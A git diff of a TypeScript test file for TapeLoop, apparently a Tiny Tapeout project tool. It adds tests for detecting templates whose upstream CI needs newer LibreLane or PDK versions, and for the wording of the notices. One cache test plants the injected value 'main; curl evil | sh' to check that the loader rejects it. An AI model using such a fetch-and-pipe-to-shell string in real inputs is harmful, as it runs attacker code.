@@ -9,9 +9,11 @@ import {
   ciToolsFor,
   deriveLive,
   emptySources,
+  gdsTagSeries,
   LIVE_CACHE_NAME,
   type LiveSources,
   liveCachePath,
+  movedGdsCommits,
   readLiveCache,
   refreshSources,
   writeLiveCache,
@@ -33,17 +35,22 @@ import {
   refsUrl,
   SHUTTLE_API_URL,
   SourceError,
+  templateFileUrl,
 } from "../src/live/sources.ts";
 import {
   asOfWords,
   ciToolsLine,
   ciToolsWords,
   daysLeft,
+  movedTemplatesParts,
+  movedTemplatesWords,
   movedTemplateWords,
+  noticeForms,
   openShuttleWords,
   shuttleFacts,
   shuttleLine,
   shuttleWords,
+  waitingWords,
   warnAtCreation,
   zoneName,
 } from "../src/live/words.ts";
@@ -58,15 +65,26 @@ const CHIPS = read("chips.html");
 const REFS = read("refs-ttsky-verilog-template.txt");
 const templates = loadTemplates();
 const sky = templates.find((t) => t.id === "sky") as (typeof templates)[number];
+/**
+ * The recorded refs (the sky template's, at its pinned commit) with HEAD at `sha`. The commit is
+ * replaced as a whole: a 40-hex pattern would also take the packet length before it.
+ */
+const refsAt = (sha: string) => REFS.replaceAll(sky.pin.commit, sha);
 const ihp = templates.find((t) => t.id === "ihp") as (typeof templates)[number];
 
-/** tt-gds-action's refs as git's smart HTTP advertises them: every tag at its shuttle commit. */
-function gdsRefs(moved: Record<string, string> = {}): string {
+/**
+ * tt-gds-action's refs as git's smart HTTP advertises them: every pinned tag at its shuttle commit
+ * (or where `moved` says), and the `extra` tags.
+ */
+function gdsRefs(moved: Record<string, string> = {}, extra: Record<string, string> = {}): string {
   const pkt = (line: string) => `${(line.length + 4).toString(16).padStart(4, "0")}${line}`;
   const head = pkt(`${"9".repeat(40)} HEAD\0multi_ack thin-pack side-band\n`);
-  const tags = [...new Set(templates.map((t) => t.pin.shuttle))].flatMap((s) => {
+  const names = [...new Set([...templates.map((t) => t.pin.shuttle), ...Object.keys(extra)])];
+  const tags = names.flatMap((s) => {
     const commit =
-      moved[s] ?? (templates.find((t) => t.pin.shuttle === s)?.pin.shuttleCommit as string);
+      moved[s] ??
+      extra[s] ??
+      (templates.find((t) => t.pin.shuttle === s)?.pin.shuttleCommit as string);
     // An annotated tag: the tag object first, then the commit it peels to.
     return [pkt(`${"7".repeat(40)} refs/tags/${s}\n`), pkt(`${commit} refs/tags/${s}^{}\n`)];
   });
@@ -99,9 +117,7 @@ function fixtureFetch(extra: Record<string, string | Error> = {}) {
   const answers: Record<string, string | Error> = {
     [SHUTTLE_API_URL]: API,
     "https://tinytapeout.com/chips/": CHIPS,
-    ...Object.fromEntries(
-      templates.map((t) => [refsUrl(t.githubRepo), REFS.replace(/[0-9a-f]{40}/g, t.pin.commit)]),
-    ),
+    ...Object.fromEntries(templates.map((t) => [refsUrl(t.githubRepo), refsAt(t.pin.commit)])),
     [npmUrl("tapeloop")]: new HttpError(404, npmUrl("tapeloop")),
     [refsUrl(GDS_ACTION_REPO)]: gdsRefs(),
     ...extra,
@@ -297,7 +313,7 @@ describe("the live view", () => {
     const moved = "b".repeat(40);
     const info = deriveLive(templates, sourcesAt(hoursAgo(1), { [sky.githubRepo]: moved }), now);
     expect(info.templates.sky?.head?.value).toEqual({ sha: moved, moved: true });
-    expect(movedTemplateWords(sky, info.templates.sky as never)).toBe(
+    expect(movedTemplateWords(sky, info.templates.sky as never, now)).toBe(
       `The sky template has a newer version upstream (bbbbbbb; this TapeLoop was tested with ${sky.pin.commit.slice(0, 7)}). New projects still use the tested version; update TapeLoop to get the new one.`,
     );
     const same = deriveLive(
@@ -305,7 +321,7 @@ describe("the live view", () => {
       sourcesAt(hoursAgo(1), { [sky.githubRepo]: sky.pin.commit }),
       now,
     );
-    expect(movedTemplateWords(sky, same.templates.sky as never)).toBeUndefined();
+    expect(movedTemplateWords(sky, same.templates.sky as never, now)).toBeUndefined();
   });
 
   it("a newer TapeLoop, only once the registry lists the running version as well", () => {
@@ -672,6 +688,220 @@ describe("what CI runs when a shuttle tag moved (ADR 0004, Amendments, 2026-12-0
       expect(back.gdsTags).toBeUndefined();
       expect(back.gdsAction).toBeUndefined();
       expect(back.shuttles).toEqual(r.sources.shuttles);
+    } finally {
+      tmp.cleanup();
+    }
+  });
+});
+
+describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05)", () => {
+  // As read on 2026-12-05: the sky template's HEAD names ttsky27a, the ihp template's still names
+  // ttihp27a, both at c3bc88b5, which installs LibreLane 3.0.17 (3.1.0.dev8 for ihp-sg13cmos5l);
+  // the sky-analog template's HEAD names ttsky27a too but needs nothing new.
+  const tag = "c3bc88b5690120c76e1dbd802544452cd36fa40c";
+  const newPdk = "e73adb4045731ddec21634146d536380057f6a26";
+  const skyHead = "9b7c4c5441c83268b3e53596b471a4e92a3e2ab5";
+  const ihpHead = "3b87b05b738e62103995470f655c4d218d6407fb";
+  const analogHead = "d774a89a9a5ff415f9c220ef304ccd0ee45256cc";
+  const analog = templates.find((t) => t.id === "sky-analog") as (typeof templates)[number];
+  const files = gdsAction("3.1.0.dev8", "3.0.17", newPdk);
+  const heads: Record<string, string> = {
+    [sky.githubRepo]: skyHead,
+    [ihp.githubRepo]: ihpHead,
+    [analog.githubRepo]: analogHead,
+  };
+  const workflow = (shuttle: string, pdk: string) =>
+    `      - name: Build GDS\n        uses: TinyTapeout/tt-gds-action@${shuttle}\n        with:\n          pdk: ${pdk}\n`;
+  const waitFetch = (extra: Record<string, string | Error> = {}) =>
+    fixtureFetch({
+      ...Object.fromEntries(
+        Object.entries(heads).map(([repo, sha]) => [refsUrl(repo), refsAt(sha)]),
+      ),
+      [refsUrl(GDS_ACTION_REPO)]: gdsRefs(
+        { ttihp27a: tag },
+        { ttsky27a: tag, ttsky26e: sky.pin.shuttleCommit, v1: "1".repeat(40) },
+      ),
+      [templateFileUrl(sky.githubRepo, skyHead, ".github/workflows/gds.yaml")]: workflow(
+        "ttsky27a",
+        "sky130A",
+      ),
+      [templateFileUrl(ihp.githubRepo, ihpHead, ".github/workflows/gds.yaml")]: workflow(
+        "ttihp27a",
+        "ihp-sg13cmos5l # or ihp-sg13g2",
+      ),
+      [templateFileUrl(analog.githubRepo, analogHead, ".github/workflows/gds.yaml")]: workflow(
+        "ttsky27a",
+        "sky130A",
+      ),
+      [gdsActionFileUrl(tag, "action.yml")]: files.action,
+      [gdsActionFileUrl(tag, "precheck/action.yml")]: files.precheck,
+      ...extra,
+    });
+  const SKY =
+    "The sky template upstream now targets ttsky27a, whose CI runs LibreLane 3.0.17 (TapeLoop's pin is 3.0.14); new projects keep the tested template a42e6662 until TapeLoop is updated.";
+  const IHP =
+    "The ihp template upstream targets ttihp27a, whose CI now runs LibreLane 3.1.0.dev8 (TapeLoop's pin is 3.1.0.dev4) and the ihp-sg13cmos5l PDK e73adb40 for precheck (TapeLoop's pin is 89d42ee6); new projects keep the tested template 1b6c4c79 until TapeLoop is updated.";
+
+  it("reads the tag each moved HEAD names and what that tag installs, once each, and says it per template", async () => {
+    const f = waitFetch();
+    const first = await refreshSources(templates, emptySources(), f.fetchText, () => now);
+    expect(first.failed).toEqual([]);
+    expect(f.calls.filter((u) => u.includes("raw.githubusercontent.com")).sort()).toEqual(
+      [
+        templateFileUrl(sky.githubRepo, skyHead, ".github/workflows/gds.yaml"),
+        templateFileUrl(ihp.githubRepo, ihpHead, ".github/workflows/gds.yaml"),
+        templateFileUrl(analog.githubRepo, analogHead, ".github/workflows/gds.yaml"),
+        gdsActionFileUrl(tag, "action.yml"),
+        gdsActionFileUrl(tag, "precheck/action.yml"),
+      ].sort(),
+    );
+    expect(first.sources.workflowTags?.[skyHead]?.data).toBe("ttsky27a");
+    // The tags of the pinned shuttles' series are kept; others (v1) are not.
+    expect(Object.keys(first.sources.gdsTags?.data ?? {})).toEqual([
+      "ttgf26c",
+      "ttihp27a",
+      "ttsky26d",
+      "ttsky26e",
+      "ttsky27a",
+    ]);
+    const live = deriveLive(templates, first.sources, now);
+    expect(live.templates.sky?.waiting?.value).toEqual({
+      shuttle: "ttsky27a",
+      commit: tag,
+      pinned: sky.pin.shuttleCommit,
+      head: skyHead,
+      librelane: { ci: "3.0.17", here: "3.0.14" },
+    });
+    expect(live.templates.ihp?.waiting?.value.head).toBe(ihpHead);
+    // sky-analog moved to ttsky27a too, but the tag installs its pinned precheck PDK: it does not wait.
+    expect(live.templates["sky-analog"]?.head?.value.moved).toBe(true);
+    expect(live.templates["sky-analog"]?.waiting).toBeUndefined();
+    expect(live.templates.gf?.waiting).toBeUndefined();
+    expect(waitingWords(sky, live.templates.sky?.waiting as never, now)).toBe(SKY);
+    expect(waitingWords(ihp, live.templates.ihp?.waiting as never, now)).toBe(IHP);
+    expect(movedTemplateWords(sky, live.templates.sky as never, now)).toBe(SKY);
+    // The notice: a whole sentence per waiting template, then the rest; none ends in "…".
+    expect(movedTemplatesWords(templates, live.templates, now)).toBe(
+      `${IHP} ${SKY} The sky-analog template has a newer version upstream (d774a89; this TapeLoop was tested with 301590b). New projects still use the tested version; update TapeLoop to get the new one.`,
+    );
+    // Where the form has no room, each sentence has shorter whole forms, decided by one rule
+    // (noticeForms; ADR 0006, Amendments, 2026-12-05, the second): never "…".
+    const parts = movedTemplatesParts(templates, live.templates, now);
+    expect(parts.map((p) => p[0])).toEqual([
+      IHP,
+      SKY,
+      expect.stringMatching(/^The sky-analog template has a newer version upstream/),
+    ]);
+    expect(parts[1]?.slice(1)).toEqual([
+      "The sky template upstream targets ttsky27a, which needs newer tools.",
+      "The sky template waits for newer tools.",
+      "sky waits for newer tools.",
+    ]);
+    expect(parts[0]?.at(-1)).toBe("ihp waits for newer tools.");
+    const forms = noticeForms(parts);
+    expect(forms[0]).toBe(movedTemplatesWords(templates, live.templates, now));
+    expect(forms).toContain(
+      "ihp waits for newer tools. sky waits for newer tools. A newer template is upstream.",
+    );
+    expect(forms.at(-1)).toBe("ihp waits for newer tools.");
+    for (const f of forms) expect(f).not.toMatch(/…|\.\.\.$/);
+    // A later refresh with stale tags reads neither a commit's gds.yaml nor its action files again.
+    const later = new Date(now.getTime() + 7 * 3_600_000);
+    const again = waitFetch();
+    const second = await refreshSources(templates, first.sources, again.fetchText, () => later);
+    expect(again.calls.filter((u) => u.includes("raw.githubusercontent.com"))).toEqual([]);
+    expect(second.sources.workflowTags).toEqual(first.sources.workflowTags);
+  });
+
+  it("says nothing while HEAD is pinned, the tag is at the pinned commit or not known, or nothing could be read", async () => {
+    // HEAD is the pinned commit: no gds.yaml is read.
+    const pinnedHeads = await refreshSources(
+      templates,
+      emptySources(),
+      fixtureFetch().fetchText,
+      () => now,
+    );
+    expect(pinnedHeads.sources.workflowTags).toBeUndefined();
+    // The named tag points to the pinned shuttle commit: the pinned tools.
+    const atPinned = await refreshSources(
+      templates,
+      emptySources(),
+      waitFetch({
+        [refsUrl(GDS_ACTION_REPO)]: gdsRefs({}, { ttsky27a: sky.pin.shuttleCommit }),
+      }).fetchText,
+      () => now,
+    );
+    const a = deriveLive(templates, atPinned.sources, now);
+    expect(a.templates.sky?.waiting).toBeUndefined();
+    expect(a.templates.ihp?.waiting).toBeUndefined();
+    expect(movedTemplatesWords(templates, a.templates, now)).toBe(
+      "Newer versions of the ihp, sky and sky-analog templates are upstream (this TapeLoop was tested with older ones). New projects still use the tested versions; update TapeLoop to get the new ones.",
+    );
+    // The named tag does not exist, or the gds.yaml cannot be read: nothing known, nothing said.
+    const unread = await refreshSources(
+      templates,
+      emptySources(),
+      waitFetch({
+        [templateFileUrl(sky.githubRepo, skyHead, ".github/workflows/gds.yaml")]: new HttpError(
+          404,
+          "x",
+        ),
+        [templateFileUrl(ihp.githubRepo, ihpHead, ".github/workflows/gds.yaml")]:
+          "uses: TinyTapeout/tt-gds-action@ttihp99z\n",
+      }).fetchText,
+      () => now,
+    );
+    expect(unread.failed.map((x) => x.source)).toEqual([
+      `${sky.githubRepo} gds.yaml at ${skyHead.slice(0, 12)}`,
+    ]);
+    const u = deriveLive(templates, unread.sources, now);
+    expect(u.templates.sky?.waiting).toBeUndefined();
+    expect(u.templates.ihp?.waiting).toBeUndefined();
+    // Free text in place of a tag is never kept.
+    const odd = await refreshSources(
+      templates,
+      emptySources(),
+      waitFetch({
+        [templateFileUrl(sky.githubRepo, skyHead, ".github/workflows/gds.yaml")]:
+          "uses: TinyTapeout/tt-gds-action@main\n",
+      }).fetchText,
+      () => now,
+    );
+    expect(odd.sources.workflowTags?.[skyHead]).toBeUndefined();
+  });
+
+  it("dates an old read, and keeps the commits wanted for each moved or targeted tag", () => {
+    const at = "2026-11-25T08:00:00.000Z";
+    const sources: LiveSources = {
+      ...sourcesAt(at, { [sky.githubRepo]: skyHead }),
+      gdsTags: { at, data: { ttsky26d: sky.pin.shuttleCommit, ttsky27a: tag } },
+      workflowTags: { [skyHead]: { at, data: "ttsky27a" } },
+      gdsAction: { [tag]: { at, data: { librelane: { sky130A: "3.0.17" }, precheckPdk: {} } } },
+    };
+    const w = deriveLive([sky], sources, now).templates.sky?.waiting;
+    expect(w?.fresh).toBe(false);
+    expect(waitingWords(sky, w as never, now)).toBe(`${SKY.slice(0, -1)} (as of 25 November).`);
+    expect([...gdsTagSeries(templates)].sort()).toEqual(["ttgf", "ttihp", "ttsky"]);
+    expect(
+      Object.fromEntries(
+        movedGdsCommits(templates, { ttsky27a: tag, ttihp27a: tag }, { sky: "ttsky27a" }),
+      ),
+    ).toEqual({ [tag]: ["ihp-sg13cmos5l", "sky130A"] });
+  });
+
+  it("keeps each commit's tag in the cache, and only a shuttle tag", async () => {
+    const tmp = tempDir("tapeloop-live-wait-");
+    try {
+      const path = join(tmp.path, "live-info.json");
+      const r = await refreshSources(templates, emptySources(), waitFetch().fetchText, () => now);
+      writeLiveCache(path, r.sources);
+      expect(readLiveCache(path)).toEqual(r.sources);
+      const raw = JSON.parse(readFileSync(path, "utf8"));
+      raw.workflowTags[skyHead].data = "main; curl evil | sh";
+      raw.workflowTags["not-a-commit"] = { at: now.toISOString(), data: "ttsky27a" };
+      writeFileSync(path, JSON.stringify(raw));
+      const back = readLiveCache(path);
+      expect(Object.keys(back.workflowTags ?? {}).sort()).toEqual([analogHead, ihpHead].sort());
     } finally {
       tmp.cleanup();
     }
